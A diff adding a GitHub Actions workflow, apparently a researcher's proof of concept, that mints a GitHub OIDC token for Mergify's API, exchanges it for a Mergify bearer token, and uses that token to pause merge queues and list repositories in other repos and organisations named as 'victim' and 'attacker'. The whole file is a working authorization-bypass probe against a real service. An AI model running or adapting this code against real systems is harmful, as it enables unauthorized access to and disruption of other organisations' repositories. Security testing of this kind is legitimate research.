@@ -1,0 +1,29 @@
+name: oidc-probe
+on:
+  push:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        shell: python
+        run: |
+          import os, json, base64, urllib.request, urllib.error
+          def http(m, u, b=None, h={}):
+              rq = urllib.request.Request(u, method=m, data=json.dumps(b).encode() if b is not None else None, headers={"Content-Type": "application/json", "User-Agent": "probe", **h})
+              try:
+                  with urllib.request.urlopen(rq, timeout=30) as r: return r.status, r.read().decode()
+              except urllib.error.HTTPError as e: return e.code, e.read().decode()
+          idt = json.loads(http("GET", os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"] + "&audience=https://api.mergify.com", None, {"Authorization": "Bearer " + os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]})[1])["value"]
+          p = idt.split(".")[1]; c = json.loads(base64.urlsafe_b64decode(p + "=" * (-len(p) % 4)))
+          print("CLAIMS", {k: c.get(k) for k in ("ref", "ref_type", "base_ref", "head_ref", "event_name", "repository", "workflow_ref", "actor", "sub")})
+          s, t = http("POST", "https://api.mergify.com/v1/ci/oidc/exchange", {"id_token": idt}); d = json.loads(t)
+          print("EXCHANGE", s, {k: v for k, v in d.items() if k != "token"})
+          if "token" in d:
+              h = {"Authorization": "Bearer " + d["token"]}
+              me = os.environ["GITHUB_REPOSITORY"]
+              for m, path, b in (("GET", "/application", None), ("PUT", "/repos/" + me + "/merge-queue/pause", {"reason": "oidc probe " + os.environ["GITHUB_REF"]}), ("GET", "/repos/" + me + "/merge-queue/pause", None), ("PUT", "/repos/abhnv7-mgfy-victim/payments-private/merge-queue/pause", {"reason": "cross repo"}), ("PUT", "/repos/abhnv7-mgfy-attacker/attacker-repo/merge-queue/pause", {"reason": "cross org"}), ("GET", "/orgs/abhnv7-mgfy-victim/repositories", None), ("GET", "/repos/" + me + "/scheduled_freeze", None)):
+                  s, t = http(m, "https://api.mergify.com/v1" + path, b, h); print("USE", m, path, s, t[:160])
